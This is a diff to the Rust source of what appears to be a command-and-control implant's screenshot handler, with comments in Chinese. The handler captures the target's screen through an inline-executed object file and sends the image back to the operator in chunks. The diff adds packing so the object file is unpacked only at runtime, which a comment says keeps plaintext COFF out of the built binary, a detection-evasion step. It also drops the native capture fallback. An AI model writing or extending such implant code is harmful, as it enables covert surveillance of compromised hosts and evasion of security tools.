@@ -1,10 +1,10 @@
 //! 2510 截图 handler。
 
 use red_cell_common::demon::DemonCommand;
-use tracing::{debug, warn};
+use tracing::warn;
 
-use super::chunk_bof::{ChunkedBofOutcome, run_once};
-use super::{DispatchResult, Response, write_bytes_le, write_u32_le};
+use super::chunk_bof::run_once;
+use super::{DispatchResult, Response, error_output_response, write_bytes_le, write_u32_le};
 
 // ─── 2510 截图 BOF ─────────────────────────────────────────────────────────
 
@@ -12,7 +12,11 @@ use super::{DispatchResult, Response, write_bytes_le, write_u32_le};
 ///
 /// 只在 Windows 上参与编译：非 Windows 构建没有 BOF 加载器。
 #[cfg(windows)]
-const SCREENSHOT_BOF_OBJECT: &[u8] = include_bytes!("../../bofs/screenshot/screenshot.o");
+const SCREENSHOT_BOF_PACKED: &[u8] = include_bytes!(concat!(env!("OUT_DIR"), "/screenshot.o.obf"));
+/// 打包态目标文件；首次使用时解包并缓存，产物里不出现 COFF 明文。
+#[cfg(windows)]
+static SCREENSHOT_BOF_OBJECT: std::sync::LazyLock<Vec<u8>> =
+    std::sync::LazyLock::new(|| crate::bof_blob::unpack(SCREENSHOT_BOF_PACKED));
 
 // ─── COMMAND_SCREENSHOT (2510) ──────────────────────────────────────────────
 
@@ -21,8 +25,7 @@ const SCREENSHOT_BOF_OBJECT: &[u8] = include_bytes!("../../bofs/screenshot/scree
 /// The screenshot command takes no arguments from the server.
 ///
 /// 优先走 BOF（`bofs/screenshot/screenshot.c`）：BMP 头拼装和 GDI 调用放进
-/// 可替换的 `.o`，结果经 `SlEmitChunk` 分片回传；加载器不可用或 BOF 异常时
-/// 回落下面的原生实现，行为不变。
+/// 可替换的 `.o`，结果经 `SlEmitChunk` 分片回传；失败直接返回错误，不回退原生实现。
 ///
 /// Outgoing payload (LE): `[success: u32][image_len: u32][image_bytes…]`
 ///
@@ -30,20 +33,22 @@ const SCREENSHOT_BOF_OBJECT: &[u8] = include_bytes!("../../bofs/screenshot/scree
 /// On failure (unsupported platform or GDI error), `success = 0`.
 pub(super) fn handle_screenshot(request_id: u32) -> DispatchResult {
     #[cfg(windows)]
-    if let Some(result) = run_screenshot_bof(request_id) {
-        return result;
+    {
+        run_screenshot_bof(request_id)
     }
 
     #[cfg(not(windows))]
-    let _ = request_id;
-
-    native_screenshot_result()
+    {
+        let _ = request_id;
+        native_screenshot_result()
+    }
 }
 
 /// 原生抓屏回包：`[success u32 LE][image_len u32 LE][BMP]`。
 ///
 /// BOF 路径不可用时由 [`handle_screenshot`] 调用；单测也直接调它来校验原生
 /// 回包格式，避免依赖 BOF 是否可用。
+#[cfg_attr(windows, allow(dead_code))]
 pub(super) fn native_screenshot_result() -> DispatchResult {
     let bmp = crate::platform::capture_screenshot();
     let mut out = Vec::new();
@@ -61,31 +66,20 @@ pub(super) fn native_screenshot_result() -> DispatchResult {
 
 /// 用 BOF 抓一次屏。
 ///
-/// 返回 `None` 表示 BOF 路径不可用（加载器缺失、符号没解析、异常、零分片），
-/// 调用方应回落原生抓屏；`Some` 是已经编好分片回包的结果。
+/// 失败（加载器缺失、符号没解析、异常、零分片）直接返回错误，不再回落原生抓屏。
 #[cfg(windows)]
-fn run_screenshot_bof(request_id: u32) -> Option<DispatchResult> {
-    match run_once(SCREENSHOT_BOF_OBJECT, &[], request_id) {
-        ChunkedBofOutcome::Unavailable => {
-            debug!("CommandScreenshot: BOF 加载器不可用，回落原生抓屏");
-            None
-        }
-        ChunkedBofOutcome::Failed(message) => {
-            warn!(%message, "CommandScreenshot: BOF 执行异常，回落原生抓屏");
-            None
-        }
-        ChunkedBofOutcome::Chunks(chunks) if chunks.is_empty() => {
-            // BOF 自己一定会发失败响应；零分片说明执行路径被提前打断，
-            // 这时补一次原生抓屏比让操作员干等更可靠。
-            warn!("CommandScreenshot: BOF 未产出任何分片，回落原生抓屏");
-            None
-        }
-        ChunkedBofOutcome::Chunks(chunks) => Some(DispatchResult::MultiRespond(
+fn run_screenshot_bof(request_id: u32) -> DispatchResult {
+    match run_once(&SCREENSHOT_BOF_OBJECT, &[], request_id) {
+        Ok(chunks) => DispatchResult::MultiRespond(
             chunks
                 .into_iter()
                 .map(|payload| Response::new(DemonCommand::CommandInlineExecute, payload))
                 .collect(),
-        )),
+        ),
+        Err(message) => {
+            warn!(%message, "CommandScreenshot: 内联执行失败");
+            error_output_response(&format!("CommandScreenshot: 内联执行失败：{message}"))
+        }
     }
 }
 
